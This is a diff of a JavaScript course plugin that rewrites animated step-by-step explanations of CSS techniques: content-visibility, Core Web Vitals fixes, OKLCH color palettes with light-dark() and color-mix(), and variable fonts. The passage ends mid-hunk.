+        title: "content-visibility: auto & Core Web Vitals (LCP, CLS, INP)",
+        legend: [["lg-done", "rendered"], ["lg-cmp", "skipped by content-visibility: auto"], ["lg-act", "just became relevant"]],
         build() {
+            const ch = ["Ch 1", "Ch 2", "Ch 3", "Ch 4", "Ch 42"];
+            const view = (marks, tags) => stackHTML(rowHTML("chapters", []), cellsHTML(ch, marks, tags));
+            const start = view({ 0: "is-done", 1: "is-done", 2: "is-cmp", 3: "is-cmp", 4: "is-cmp" }, { 0: "shown", 1: "shown", 2: "480px", 3: "480px", 4: "480px" });
+            const css = [".api-chapter:nth-child(n + 3) {", "  content-visibility: auto;", "  contain-intrinsic-size: auto 480px;", "}"];
             return trace([
                 {
-                    stage: cellsHTML(
-                        ["Ch 1 (Visible)", "Ch 2 (Visible)", "Ch 3 (Skipped!)", "Ch 4..50 (Skipped!)"],
-                        { 0: "is-done", 1: "is-done", 2: "is-cmp", 3: "is-cmp" },
-                        { 0: "rendered", 1: "rendered", 2: "auto 480px", 3: "auto 480px" }
-                    ),
-                    note: "Initial load: Chapters 1–2 render immediately; Chapters 3–50 have <code>content-visibility: auto; contain-intrinsic-size: auto 480px</code>, cutting layout from <code>390ms → 45ms</code>!",
+                    stage: stackHTML(view({ 0: "is-done", 1: "is-done", 2: "is-done", 3: "is-done", 4: "is-done" }, {}), factRow("initial render", [{ t: "all 50 chapters", c: "is-bad" }, { t: "390ms", c: "is-bad" }])),
+                    note: "A page with 50 chapters. By default the browser styles, lays out and paints <b>all</b> of them, although only two fit on screen.",
                 },
                 {
-                    stage: rowHTML("Ctrl+F & #hash Check", [{ t: "User searches 'Webhooks' in Ch 42 -> browser auto-renders Ch 42 & jumps cleanly!", c: "is-done" }]),
-                    note: "Unlike JS virtual lists that remove DOM nodes, <code>content-visibility: auto</code> keeps all 50 chapters searchable via <code>Cmd/Ctrl + F</code>!",
+                    stage: codeHTML(css, { 1: "is-act" }),
+                    note: "<code>content-visibility: auto</code> on the chapters below the fold lets the browser skip their layout and paint until they come near the screen.",
                 },
                 {
-                    stage: rowHTML("Scroll Memory (auto)", [{ t: "contain-intrinsic-size: auto 480px remembers real measured height -> 0px scroll jump!", c: "is-done" }]),
-                    note: "Once scrolled past, the <code>auto</code> keyword caches each chapter's true height so scrolling back up never shifts the scrollbar.",
+                    stage: stackHTML(codeHTML(css, { 2: "is-act" }), start),
+                    note: "A skipped chapter would be 0px tall, so <code>contain-intrinsic-size: auto 480px</code> reserves an estimated height and the scrollbar stays believable.",
                 },
                 {
-                    stage: rowHTML("CWV Triad", [
-                        { t: "LCP: parallel <link> + <img fetchpriority='high'>", c: "is-done" },
-                        { t: "CLS: width/height + size-adjust font", c: "is-done" },
-                        { t: "INP: contain: content", c: "is-done" },
-                    ]),
-                    note: "<b>Conclusion.</b> CSS containment and <code>content-visibility: auto</code> slash layout cost on long documents while preserving native browser search and SEO.",
+                    stage: stackHTML(start, factRow("initial render", [{ t: "2 chapters + placeholders", c: "is-done" }, { t: "~45ms", c: "is-done" }])),
+                    note: "First load renders only chapters 1 and 2. Rendering work falls from about <code>390ms</code> to <code>45ms</code>.",
+                },
+                {
+                    stage: view({ 0: "is-done", 1: "is-done", 2: "is-active", 3: "is-cmp", 4: "is-cmp" }, { 2: "620px" }),
+                    note: "The user scrolls near chapter 3, so it is rendered just in time. Its real height (here <code>620px</code>) replaces the estimate.",
+                },
+                {
+                    stage: view({ 0: "is-cmp", 1: "is-cmp", 2: "is-cmp", 3: "is-active", 4: "is-cmp" }, { 2: "620px", 3: "shown" }),
+                    note: "Now chapter 4 is on screen, and chapter 3 has left it and is skipped again. Thanks to <code>auto</code> it keeps its measured <code>620px</code>, so scrolling back causes no jump.",
+                },
+                {
+                    stage: stackHTML(view({ 4: "is-active", 0: "is-cmp", 1: "is-cmp", 2: "is-cmp", 3: "is-cmp" }, { 4: "found" }), factRow("Ctrl+F", [{ t: "'Webhooks' in Ch 42", c: "is-act" }])),
+                    note: "The skipped text is still in the DOM. <code>Ctrl+F</code> and <code>#webhooks</code> links find chapter 42 and render it, unlike a JavaScript virtual list.",
+                },
+                {
+                    stage: factRow("do not use it on", [{ t: "above-the-fold sections", c: "is-bad" }, { t: "wrappers with overflowing menus", c: "is-bad" }]),
+                    note: "Trade-off: visible sections must render anyway, and the containment it implies <b>clips</b> a tooltip or dropdown that sticks out of the section.",
+                },
+                {
+                    stage: stackHTML(factRow("LCP <= 2.5s", [{ t: "<link>, not @import", c: "is-done" }, { t: "<img fetchpriority>", c: "is-done" }]), factRow("CLS <= 0.10", [{ t: "width / height", c: "is-done" }, { t: "reserved slots", c: "is-done" }]), factRow("INP <= 200ms", [{ t: "contain: content", c: "is-done" }])),
+                    note: "Each Core Web Vital has its CSS habit: early discovery for LCP, reserved space for CLS, and containment so an update stays inside one card for INP.",
+                },
+                {
+                    stage: factRow("result", [{ t: "less render work", c: "is-done" }, { t: "search and links still work", c: "is-done" }]),
+                    note: "<b>Conclusion.</b> Use <code>content-visibility: auto</code> with <code>contain-intrinsic-size: auto &lt;length&gt;</code> on long below-the-fold content.",
                 },
             ]);
         },
     };
 
     VIZ["q35-cwv-containment"] = {
-        title: "Fixing 3 Core Web Vitals Killers: @import Waterfall, CSS Hero & Async Slot CLS",
-        legend: [["lg-out", "3.8s LCP / 0.24 CLS"], ["lg-done", "1.5s LCP / 0.00 CLS"]],
+        title: "Fixing 3 Core Web Vitals Problems: @import Waterfall, CSS Hero & Async Slot CLS",
+        legend: [["lg-out", "slow or shifting"], ["lg-done", "fast and stable"], ["lg-act", "in progress"]],
         options: [
             { value: "fast", label: "Optimal: Parallel <link> + <img fetchpriority='high'> + Reserved Slot" },
             { value: "slow", label: "Baseline: @import + background-image Hero + 0px Promo Div" },
         ],
         build(opt = "fast") {
+            const net = (a, b, c) => stackHTML(factRow("app.css", [a]), factRow("tokens.css", [b]), factRow("hero.avif", [c]));
+            const page = (banner, state, top) =>
+                layoutStageSVG(760, 196, "viewport", [
+                    { x: 40, y: 34, w: 680, h: 36, label: banner, state },
+                    { x: 40, y: top, w: 680, h: 60, label: "<main> article", state: state === "n-out" ? "n-out" : "n-idle" },
+                ]);
             if (opt === "slow") {
                 return trace([
                     {
-                        stage: rowHTML("Bottleneck 1 (@import)", [{ t: "HTML -> app.css (RTT 1) -> discovers @import tokens.css (RTT 2)!", c: "is-out" }]),
-                        note: "Chained <code>@import</code> inside CSS hides <code>tokens.css</code> from the HTML Preload Scanner, serializing downloads!",
+                        stage: net({ t: "not started" }, { t: "unknown" }, { t: "unknown" }),
+                        note: "The article has <code>LCP = 3.8s</code> and <code>CLS = 0.24</code>. Follow what the browser can discover, and when.",
                     },
                     {
-                        stage: rowHTML("Bottleneck 2 (CSS Hero)", [{ t: ".hero { background-image: url(hero.avif) } -> hidden until Render Tree!", c: "is-out" }]),
-                        note: "Browser doesn't even start fetching <code>hero.avif</code> until both CSS files finish and match <code>.hero</code> (<code>LCP = 3.8s</code>)!",
+                        stage: net({ t: "downloading", c: "is-act" }, { t: "unknown" }, { t: "unknown" }),
+                        note: "The HTML names only <code>app.css</code>, so the preload scanner can start just that one file.",
                     },
                     {
-                        stage: rowHTML("Bottleneck 3 (Async Banner)", [{ t: "#promo-banner grows 0px -> 120px at t=900ms -> pushes <main> down (CLS=0.24)!", c: "is-out" }]),
-                        note: "Unreserved async top slot fails Core Web Vitals CLS (<code>0.24 &gt; 0.10</code>) in a single shift.",
+                        stage: net({ t: "arrived", c: "is-done" }, { t: "starts only now", c: "is-bad" }, { t: "unknown" }),
+                        note: "Inside it, the browser finds <code>@import</code>. <code>tokens.css</code> starts a whole round trip late: a <b>waterfall</b>.",
                     },
                     {
-                        stage: rowHTML("verdict", [{ t: "LCP = 3.8s (FAIL) | CLS = 0.24 (FAIL)", c: "is-out" }]),
-                        note: "<b>Conclusion.</b> Hiding critical assets inside CSS files and injecting unsized banners above the fold cripples Core Web Vitals.",
+                        stage: net({ t: "arrived", c: "is-done" }, { t: "arrived", c: "is-done" }, { t: "starts only now", c: "is-bad" }),
+                        note: "Only after the CSS is applied does <code>.hero</code> match, and only then is <code>background-image: url(hero.avif)</code> requested.",
+                    },
+                    {
+                        stage: factRow("LCP", [{ t: "hero paints at 3.8s", c: "is-bad" }, { t: "target <= 2.5s", c: "is-act" }]),
+                        note: "The largest element is the last one to arrive, so <code>LCP = 3.8s</code> fails.",
+                    },
+                    {
+                        stage: page("#promo-banner: 0px tall", "n-idle", 74),
+                        note: "Meanwhile the empty <code>#promo-banner</code> takes no space, and <code>&lt;main&gt;</code> sits at the top. The user starts reading.",
+                    },
+                    {
+                        stage: page("banner arrives: 120px", "n-out", 130),
+                        note: "At <code>900ms</code> the <code>120px</code> banner is injected and pushes <code>&lt;main&gt;</code> down under the reader's eyes.",
+                    },
+                    {
+                        stage: factRow("score", [{ t: "LCP 3.8s: FAIL", c: "is-bad" }, { t: "CLS 0.24: FAIL (> 0.10)", c: "is-bad" }]),
+                        note: "<b>Conclusion.</b> Assets hidden inside CSS are found late, and unsized content above the fold moves the page. Both fail Core Web Vitals.",
                     },
                 ]);
             }
             return trace([
                 {
-                    stage: rowHTML("Fix 1: Parallel <link>s", [{ t: "Preload Scanner starts tokens.css, app.css, AND hero.avif at t = 0ms!", c: "is-done" }]),
-                    note: "Step 1: Replacing <code>@import</code> with parallel <code>&lt;link rel=\"stylesheet\"&gt;</code> tags eliminates a full network RTT.",
+                    stage: factRow("audit", [{ t: "@import", c: "is-bad" }, { t: "CSS background hero", c: "is-bad" }, { t: "0px promo slot", c: "is-bad" }]),
+                    note: "Three problems to fix, starting at <code>LCP = 3.8s</code> and <code>CLS = 0.24</code>.",
                 },
                 {
-                    stage: rowHTML("Fix 2: Real Hero <img>", [{ t: "<img fetchpriority='high' width='1600' height='680'> + Grid 1/1 text overlay", c: "is-done" }]),
-                    note: "Step 2: Real HTML <code>&lt;img fetchpriority=\"high\"&gt;</code> downloads immediately from byte 1 (<code>LCP &lt;= 1.5s</code>).",
+                    stage: codeHTML(['<link rel="stylesheet" href="/tokens.css">', '<link rel="stylesheet" href="/app.css">'], { 0: "is-done", 1: "is-done" }),
+                    note: "Fix 1: replace <code>@import</code> with two <code>&lt;link&gt;</code> tags, so both stylesheets are named in the HTML.",
                 },
                 {
-                    stage: rowHTML("Fix 3: Reserved Promo Slot", [{ t: ".promo-slot { min-block-size: 120px; contain: layout } -> 0.00px shift!", c: "is-done" }]),
-                    note: "Step 3: Reserving <code>min-block-size: 120px</code> holds exact vertical space before async injection arrives.",
+                    stage: codeHTML(['<img src="/hero.avif" fetchpriority="high"', '     width="1600" height="680" alt="...">', "/* headline and image share one Grid cell */"], { 0: "is-done", 1: "is-done" }),
+                    note: "Fix 2: make the hero a real <code>&lt;img fetchpriority=\"high\"&gt;</code> and lay the headline over it with a single-cell Grid.",
                 },
                 {
-                    stage: rowHTML("Verified CWV", [{ t: "LCP = 1.5s (GOOD)", c: "is-done" }, { t: "CLS = 0.00 (GOOD)", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Keep critical stylesheets and LCP images visible to the HTML Preload Scanner and pre-reserve async above-the-fold slots.",
+                    stage: net({ t: "downloading", c: "is-act" }, { t: "downloading", c: "is-act" }, { t: "downloading", c: "is-act" }),
+                    note: "Now the preload scanner sees all three files in the HTML and requests them <b>in parallel</b> at the start.",
+                },
+                {
+                    stage: factRow("LCP", [{ t: "hero paints by ~1.5s", c: "is-done" }, { t: "target <= 2.5s", c: "is-done" }]),
+                    note: "No chain of round trips remains, so the hero paints early.",
+                },
+                {
+                    stage: page("reserved slot: min-block-size 120px", "n-act", 130),
+                    note: "Fix 3: <code>.promo-slot { min-block-size: 120px }</code> holds the space from the first paint, so <code>&lt;main&gt;</code> starts in its final position.",
+                },
+                {
+                    stage: page("banner fills the slot", "n-done", 130),
+                    note: "At <code>900ms</code> the banner appears inside the reserved box. <code>&lt;main&gt;</code> does not move by a single pixel.",
+                },
+                {
+                    stage: factRow("score", [{ t: "LCP 1.5s: GOOD", c: "is-done" }, { t: "CLS 0.00: GOOD", c: "is-done" }]),
+                    note: "<b>Conclusion.</b> Keep stylesheets and the LCP image visible in the HTML, and reserve space for anything that arrives late.",
                 },
             ]);
         },
     };
 
     VIZ["t36-oklch-color-mix"] = {
-        title: "Perceptual Color Science: Why HSL L=50% Lies vs Uniform OKLCH L=0.78",
-        legend: [["lg-out", "12.9x luminance mismatch!"], ["lg-done", "uniform perceptual WCAG contrast"]],
+        title: "Perceptual Color: Why HSL L=50% Misleads vs Uniform OKLCH L",
+        legend: [["lg-out", "contrast failure"], ["lg-done", "uniform, readable"], ["lg-act", "current step"]],
         options: [
             { value: "oklch", label: "oklch(0.78 0.13 H) — Uniform Contrast Across All Hues" },
             { value: "hsl", label: "hsl(H 100% 50%) — Yellow 0.928 vs Blue 0.072 Luminance!" },
         ],
         build(opt = "oklch") {
+            const names = ["yellow", "green", "red", "blue"];
             if (opt === "hsl") {
+                const lum = (marks) => stackHTML(barsHTML([93, 72, 21, 7], marks), rowHTML("luminance %", names.map((n) => ({ t: n }))));
                 return trace([
                     {
-                        stage: barsHTML([93, 72, 21, 7], { 0: "is-out", 3: "is-out" }),
-                        note: "All 4 bars have <b>identical <code>L = 50%</code> in HSL</b>: Yellow (<code>0.928</code>), Green (<code>0.715</code>), Red (<code>0.213</code>), Blue (<code>0.072</code>)!",
+                        stage: rowHTML("same L = 50%", [{ t: "hsl(60 100% 50%)" }, { t: "hsl(120 100% 50%)" }, { t: "hsl(0 100% 50%)" }, { t: "hsl(240 100% 50%)" }]),
+                        note: "Four colors with identical saturation and <code>L = 50%</code>. HSL says they are equally light. Are they?",
                     },
                     {
-                        stage: rowHTML("Dark Card Test (#0f172a)", [{ t: "hsl(240 100% 50%) Blue = 1.9:1 contrast -> UNREADABLE FAIL!", c: "is-out" }]),
-                        note: "Rotating <code>--hue</code> to <code>240</code> (blue) on dark mode produces unreadable dark-navy text.",
+                        stage: lum({ 0: "is-act" }),
+                        note: "Measure real relative luminance. Yellow reaches <code>0.928</code>, almost as bright as white.",
                     },
                     {
-                        stage: rowHTML("Light Card Test (#ffffff)", [{ t: "hsl(60 100% 50%) Yellow = 1.07:1 contrast -> INVISIBLE FAIL!", c: "is-out" }]),
-                        note: "Rotating <code>--hue</code> to <code>60</code> (yellow) on white mode produces unreadable neon-yellow text!",
+                        stage: lum({ 0: "is-act", 3: "is-out" }),
+                        note: "Blue reaches only <code>0.072</code>. At the same <code>L</code>, yellow is <code>12.9x</code> more luminous than blue.",
                     },
                     {
-                        stage: rowHTML("Gradient Mud Test", [{ t: "linear-gradient(90deg, #06b6d4, #f43f5e) dips through washed-out sRGB grey!", c: "is-out" }]),
-                        note: "<b>Conclusion.</b> HSL lightness ignores human perception, breaking automated multi-hue token palettes.",
+                        stage: factRow("blue on #0f172a", [{ t: "hsl(240 100% 50%)", c: "is-act" }, { t: "2.1:1 FAIL", c: "is-bad" }]),
+                        note: "Use one formula with a variable hue on a dark card: at <code>--hue: 240</code> the text is dark navy on dark navy.",
+                    },
+                    {
+                        stage: factRow("yellow on #ffffff", [{ t: "hsl(60 100% 50%)", c: "is-act" }, { t: "1.07:1 FAIL", c: "is-bad" }]),
+                        note: "On a white card the same formula fails at the other end: at <code>--hue: 60</code> the text is nearly invisible.",
+                    },
+                    {
+                        stage: factRow("text needs", [{ t: "4.5:1 (AA)", c: "is-act" }, { t: "no single HSL L works for every hue", c: "is-bad" }]),
+                        note: "Raising <code>L</code> helps blue and hurts yellow. A theme generator cannot rely on HSL lightness.",
+                    },
+                    {
+                        stage: factRow("sRGB gradient", [{ t: "#06b6d4" }, { t: "rgb(125 123 153) grey", c: "is-bad" }, { t: "#f43f5e" }]),
+                        note: "Mixing in sRGB has a related problem: halfway from cyan to rose the color is a dull grey.",
+                    },
+                    {
+                        stage: factRow("verdict", [{ t: "HSL L is not perceived lightness", c: "is-bad" }, { t: "use oklch()", c: "is-done" }]),
+                        note: "<b>Conclusion.</b> HSL lightness ignores human vision, so equal <code>L</code> values give very unequal contrast. Use <code>oklch()</code>.",
                     },
                 ]);
             }
+            const bars = (marks) => stackHTML(barsHTML([78, 78, 78, 78], marks), rowHTML("L %", [{ t: "amber 80" }, { t: "emerald 155" }, { t: "blue 240" }, { t: "violet 305" }]));
+            const allDone = { 0: "is-done", 1: "is-done", 2: "is-done", 3: "is-done" };
             return trace([
                 {
-                    stage: barsHTML([78, 78, 78, 78], { 0: "is-done", 1: "is-done", 2: "is-done", 3: "is-done" }),
-                    note: "In <code>oklch(0.78 0.13 var(--hue))</code>, Amber (<code>80</code>), Emerald (<code>155</code>), Blue (<code>240</code>), and Violet (<code>305</code>) share <b>uniform perceptual lightness</b>!",
+                    stage: rowHTML("oklch(L C H)", [{ t: "L = perceived lightness", c: "is-act" }, { t: "C = chroma" }, { t: "H = hue angle" }]),
+                    note: "<code>oklch()</code> is built on a model of human vision. Its first number is the lightness <b>as people see it</b>.",
                 },
                 {
-                    stage: rowHTML("Dual-Theme Token", [{ t: "--_fg: light-dark(oklch(0.36 0.13 var(--hue)), oklch(0.80 0.13 var(--hue)))", c: "is-done" }]),
-                    note: "Pairing <code>oklch()</code> with <code>light-dark()</code> guarantees WCAG AA contrast across all 360 hue angles in both light and dark modes!",
+                    stage: bars({ 0: "is-act" }),
+                    note: "Start with amber: <code>oklch(0.78 0.13 80)</code>.",
                 },
                 {
-                    stage: rowHTML("Derived Tint & Border", [{ t: "color-mix(in oklch, var(--_fg) 14%, transparent) -> deletes --rgb triplets!", c: "is-done" }]),
-                    note: "<code>color-mix()</code> and relative <code>oklch(from var(--brand) calc(l + 0.06) c h)</code> derive hover/alpha variants from 1 single token.",
+                    stage: bars(allDone),
+                    note: "Rotate only the hue: <code>155</code>, <code>240</code>, <code>305</code>. Lightness stays <code>0.78</code> and the colors look equally light.",
                 },
                 {
-                    stage: rowHTML("Vibrant Gradient", [{ t: "linear-gradient(in oklch 90deg, #06b6d4, #f43f5e) -> rich midtones, 0 grey mud", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Build modern design-system palettes in <code>oklch()</code> with <code>color-mix()</code> and <code>light-dark()</code>.",
+                    stage: factRow("on #0f172a", [{ t: "all four similar contrast", c: "is-done" }]),
+                    note: "So one dark-theme rule stays readable for every hue. Changing <code>--hue</code> does not break contrast the way HSL does.",
+                },
+                {
+                    stage: codeHTML(["--_fg: light-dark(", "  oklch(0.36 0.13 var(--hue)),   /* light theme */", "  oklch(0.80 0.13 var(--hue))    /* dark theme  */", ");"], { 1: "is-act", 2: "is-act" }),
+                    note: "<code>light-dark()</code> picks the first value in a light scheme and the second in a dark one (needs <code>color-scheme: light dark</code>).",
+                },
+                {
+                    stage: stackHTML(factRow("source", [{ t: "--_fg", c: "is-act" }]), factRow("color-mix", [{ t: "14% fill", c: "is-done" }, { t: "32% border", c: "is-done" }])),
+                    note: "<code>color-mix(in oklch, var(--_fg) 14%, transparent)</code> derives tints and borders. No <code>--r, --g, --b</code> triplets.",
+                },
+                {
+                    stage: codeHTML([".btn:hover {", "  background: oklch(from var(--brand) calc(l + 0.08) c h);", "}"], { 1: "is-done" }),
+                    note: "Relative color syntax takes any <code>--brand</code> color apart and raises only its lightness for a hover state.",
+                },
+                {
+                    stage: factRow("in oklch gradient", [{ t: "#06b6d4" }, { t: "vivid middle", c: "is-done" }, { t: "#f43f5e" }]),
+                    note: "<code>linear-gradient(in oklch 90deg, ...)</code> travels around the hue wheel, so the middle keeps its chroma instead of turning grey.",
+                },
+                {
+                    stage: factRow("one token", [{ t: "text", c: "is-done" }, { t: "fill", c: "is-done" }, { t: "border", c: "is-done" }, { t: "both themes", c: "is-done" }]),
+                    note: "<b>Conclusion.</b> Build palettes in <code>oklch()</code>: fix lightness per theme, vary the hue, and derive the rest with <code>color-mix()</code>.",
                 },
             ]);
         },
@@ -3836,147 +3962,283 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
 
     VIZ["q36-oklch-palette"] = {
         title: "Single-Token Status Pill Generator: HSL Failure vs OKLCH + light-dark()",
-        legend: [["lg-out", "contrast failure"], ["lg-done", "passes WCAG AA in Light & Dark"]],
+        legend: [["lg-out", "contrast failure"], ["lg-done", "passes WCAG AA"], ["lg-act", "current step"]],
         options: [
             { value: "oklch", label: "Optimal: light-dark(oklch(0.36...), oklch(0.80...)) + color-mix" },
             { value: "hsl", label: "Baseline: hsl(var(--hue) 85% 50%)" },
         ],
         build(opt = "oklch") {
+            const tones = ["H 155", "H 80", "H 240", "H 305"];
+            const pills = (marks, tags = {}) => stackHTML(rowHTML("status pills", []), cellsHTML(tones, marks, tags));
             if (opt === "hsl") {
                 return trace([
                     {
-                        stage: cellsHTML(["H=155 Green", "H=80 Yellow (FAIL light!)", "H=240 Blue (FAIL dark!)", "H=305 Purple"], { 1: "is-out", 2: "is-out" }),
-                        note: "Fixing <code>50%</code> HSL lightness fails WCAG AA on Blue in dark mode and on Yellow/Green in light mode.",
+                        stage: stackHTML(codeHTML([".pill-hsl { color: hsl(var(--hue) 85% 50%); }"], { 0: "is-act" }), pills({})),
+                        note: "Four status pills share one rule. Each sets only <code>--hue</code>: success 155, warning 80, info 240, purple 305.",
                     },
                     {
-                        stage: rowHTML("Triplet Boilerplate", [{ t: "Forced to maintain --info-r, --info-g, --info-b just for 14% alpha fill!", c: "is-out" }]),
-                        note: "Legacy <code>rgba(var(--rgb), 0.14)</code> breaks whenever a consumer passes a hex or named color.",
+                        stage: pills({ 0: "is-done", 1: "is-done" }, { 0: "11.4:1", 1: "12.4:1" }),
+                        note: "On the dark page <code>#0f172a</code>, green and yellow text are very readable.",
                     },
                     {
-                        stage: rowHTML("Manual Per-Hue Overrides", [{ t: "Requires hand-tuning 8 separate light/dark overrides for 4 status tones", c: "is-out" }]),
-                        note: "Non-uniform HSL destroys algorithmic palette generation.",
+                        stage: pills({ 0: "is-done", 1: "is-done", 2: "is-out", 3: "is-done" }, { 2: "2.0:1", 3: "4.8:1" }),
+                        note: "Blue at <code>240</code> gets only <code>2.0:1</code> on the same dark page. It fails the <code>4.5:1</code> needed for text.",
                     },
                     {
-                        stage: rowHTML("fix", [{ t: "Switch to perceptual oklch() + light-dark() + color-mix()", c: "is-done" }]),
-                        note: "<b>Conclusion.</b> Never rotate raw HSL hues at fixed lightness for accessible text badges.",
+                        stage: pills({ 0: "is-out", 1: "is-out", 2: "is-done", 3: "is-out" }, { 0: "1.6:1", 1: "1.4:1", 2: "9.0:1", 3: "3.7:1" }),
+                        note: "Switch to a white page and the result flips: blue passes, while green, yellow and purple fail.",
+                    },
+                    {
+                        stage: factRow("patch", [{ t: "4 hues x 2 themes", c: "is-act" }, { t: "8 hand-tuned values", c: "is-bad" }]),
+                        note: "To fix it in HSL you tune each tone for each theme by hand. The single-token idea is lost.",
+                    },
+                    {
+                        stage: codeHTML(["--info-r: 19; --info-g: 19; --info-b: 236;", "background: rgba(var(--info-r), var(--info-g), var(--info-b), 0.14);"], { 0: "is-out" }),
+                        note: "The soft fill needs separate RGB triplets too, and it breaks when somebody passes a hex or named color.",
+                    },
+                    {
+                        stage: factRow("cause", [{ t: "HSL L is not perceived lightness", c: "is-bad" }]),
+                        note: "The root cause is the color space: at the same HSL <code>L</code>, hues differ hugely in luminance.",
+                    },
+                    {
+                        stage: factRow("fix", [{ t: "oklch()", c: "is-done" }, { t: "light-dark()", c: "is-done" }, { t: "color-mix()", c: "is-done" }]),
+                        note: "<b>Conclusion.</b> Do not rotate HSL hues at a fixed lightness for text badges. No single value passes in both themes.",
                     },
                 ]);
             }
+            const css = [".status-pill {", "  --_fg: light-dark(oklch(0.36 0.13 var(--hue)), oklch(0.80 0.13 var(--hue)));", "  color: var(--_fg);", "  background: color-mix(in oklch, var(--_fg) 14%, transparent);", "  border: 1px solid color-mix(in oklch, var(--_fg) 32%, transparent);", "}"];
+            const all = { 0: "is-done", 1: "is-done", 2: "is-done", 3: "is-done" };
             return trace([
                 {
-                    stage: rowHTML("1. Single Public Input", [{ t: ".status-pill[data-tone='info'] { --hue: 240 } (155, 80, 240, 305)", c: "is-act" }]),
-                    note: "Step 1: Each semantic tone sets only a single hue angle <code>--hue</code>.",
+                    stage: pills({}),
+                    note: "Goal: four status tones from <b>one</b> rule, readable in light and dark themes.",
                 },
                 {
-                    stage: rowHTML("2. Perceptual Foreground", [{ t: "--_fg: light-dark(oklch(0.36 0.13 var(--hue)), oklch(0.80 0.13 var(--hue)))", c: "is-done" }]),
-                    note: "Step 2: <code>L = 0.36</code> on white and <code>L = 0.80</code> on dark slate give at least <code>7:1</code> contrast for the four hues in this course!",
+                    stage: stackHTML(codeHTML(['.status-pill[data-tone="info"] { --hue: 240; }'], { 0: "is-act" }), pills({ 2: "is-active" }, { 2: "info" })),
+                    note: "The only input of a tone is its hue angle: <code>155</code>, <code>80</code>, <code>240</code> or <code>305</code>.",
                 },
                 {
-                    stage: rowHTML("3. Automatic Surface & Rim", [{ t: "bg: color-mix(in oklch, var(--_fg) 14%, transparent); border: 32% mix", c: "is-done" }]),
-                    note: "Step 3: Background fill (<code>14%</code>) and border (<code>32%</code>) derive directly from <code>--_fg</code>.",
+                    stage: codeHTML(css, { 1: "is-act" }),
+                    note: "The text color fixes the perceived lightness: <code>L = 0.36</code> for a light page, <code>L = 0.80</code> for a dark one.",
                 },
                 {
-                    stage: cellsHTML(["Healthy (155): PASS", "Degraded (80): PASS", "Syncing (240): PASS", "Canary (305): PASS"], { 0: "is-done", 1: "is-done", 2: "is-done", 3: "is-done" }),
-                    note: "<b>Conclusion.</b> One 10-line CSS rule generates infinite accessible status tones across Light and Dark themes.",
+                    stage: stackHTML(codeHTML(css, { 3: "is-act" }), factRow("fill", [{ t: "14% of --_fg", c: "is-done" }])),
+                    note: "The pill background is the same color mixed down to <code>14%</code> with <code>color-mix()</code>.",
+                },
+                {
+                    stage: stackHTML(codeHTML(css, { 4: "is-act" }), factRow("border", [{ t: "32% of --_fg", c: "is-done" }])),
+                    note: "The border is a <code>32%</code> mix. Three colors now come from one number.",
+                },
+                {
+                    stage: stackHTML(pills(all), factRow("dark page", [{ t: "7.0 to 7.6 : 1", c: "is-done" }])),
+                    note: "Measured on the tinted pill in dark mode, every hue lands between <code>7.0:1</code> and <code>7.6:1</code>.",
+                },
+                {
+                    stage: stackHTML(pills(all), factRow("light page", [{ t: "7.7 to 9.0 : 1", c: "is-done" }])),
+                    note: "In light mode the range is <code>7.7:1</code> to <code>9.0:1</code>. All pass AA, with no per-hue overrides.",
+                },
+                {
+                    stage: factRow("new tone", [{ t: "data-tone='beta'", c: "is-act" }, { t: "set one --hue", c: "is-done" }]),
+                    note: "Adding a tone means one more line that sets <code>--hue</code>. Check its contrast once, then ship.",
+                },
+                {
+                    stage: pills(all, { 0: "ok", 1: "warn", 2: "info", 3: "beta" }),
+                    note: "<b>Conclusion.</b> One rule in <code>oklch()</code> with <code>light-dark()</code> and <code>color-mix()</code> gives readable status tones in both themes.",
                 },
             ]);
         },
     };
 
     VIZ["t37-variable-fonts-scale"] = {
-        title: "Variable Font Continuous Axes, Faux-Bold Prevention & unicode-range Shards",
-        legend: [["lg-done", "crisp vector / lazy shard"], ["lg-out", "faux-bold smear / 195KB monolith"]],
+        title: "Variable Font Axes, Faux-Bold Prevention & unicode-range Shards",
+        legend: [["lg-done", "real outlines / downloaded"], ["lg-out", "extra files or fake bold"], ["lg-act", "current step"]],
         build() {
+            const shards = (marks, tags) => stackHTML(rowHTML("font shards", []), cellsHTML(["Lat", "Grk", "Cyr"], marks, tags));
             return trace([
                 {
-                    stage: rowHTML("1. @font-face Range", [{ t: "font-weight: 100 900; -> unlocks any weight (380, 540, 650) from 1 WOFF2!", c: "is-done" }]),
-                    note: "Declaring the full <code>100 900</code> range prevents browser faux-bold smearing and replaces 6 static files with 1 variable WOFF2.",
+                    stage: factRow("static fonts", [{ t: "Regular", c: "is-cmp" }, { t: "Medium", c: "is-cmp" }, { t: "Semibold", c: "is-cmp" }, { t: "Bold", c: "is-cmp" }, { t: "4 downloads", c: "is-bad" }]),
+                    note: "With static fonts every weight is a separate file, and nothing exists between <code>400</code> and <code>500</code>.",
                 },
                 {
-                    stage: rowHTML("2. Zero-Reflow Grade", [{ t: "Custom 'GRAD' axis (or ::after bold-width reservation) -> 0px nav tab shift!", c: "is-done" }]),
-                    note: "Optical Grade thickens strokes without widening horizontal character advance boxes.",
+                    stage: factRow("1 variable WOFF2", [{ t: "wght", c: "is-done" }, { t: "wdth", c: "is-done" }, { t: "slnt / ital" }, { t: "opsz" }, { t: "GRAD (custom)" }]),
+                    note: "A variable font holds continuous <b>axes</b> in one file. Registered axes are lowercase; custom ones such as <code>GRAD</code> are uppercase.",
                 },
                 {
-                    stage: rowHTML("3. OpenType Digits", [{ t: "font-variant-numeric: tabular-nums slashed-zero -> steady prices & clear 0 vs O", c: "is-done" }]),
-                    note: "<code>tabular-nums</code> locks digits <code>0–9</code> to equal widths so live telemetry counters never vibrate sideways.",
+                    stage: codeHTML(["@font-face {", '  font-family: "InterVar";', '  src: url("inter-var.woff2") format("woff2");', "  font-weight: 100 900;  /* a range, two numbers */", "}"], { 3: "is-done" }),
+                    note: "Tell the browser the whole range: <code>font-weight: 100 900</code>. One number would limit the file to that one weight.",
                 },
                 {
-                    stage: cellsHTML(["Latin Shard (24KB): DOWNLOADED", "Greek Shard (16KB): 0 req", "Cyrillic Shard (19KB): 0 req"], { 0: "is-done", 1: "is-dim", 2: "is-dim" }),
-                    note: "<b>Conclusion.</b> Splitting variable fonts by <code>unicode-range</code> cuts initial English font download by ~85% while supporting global scripts on demand.",
